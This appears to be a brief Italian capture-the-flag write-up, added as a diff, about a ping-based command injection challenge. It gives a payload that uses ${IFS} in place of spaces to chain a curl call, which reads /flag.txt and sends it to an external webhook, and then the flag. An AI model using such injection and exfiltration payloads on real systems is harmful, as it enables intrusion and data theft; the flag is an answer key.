@@ -1,0 +1,7 @@
+Non si possono inserire spazi nel payload e l'input finisce in coda ad un comando di ping, possiamo nestare un comando insieme al ping per fare un pingback ad una mia webhook con la flag:
+
+127.0.0.1${IFS}&&${IFS}curl${IFS}https://webhook.site/ee346d32-6614-4bc0-87b7-63b1c7b47121/`cat${IFS}/flag.txt`
+
+
+
+CCIT{P1ng_P0ng_s3micol0n_g3t_fl4g}
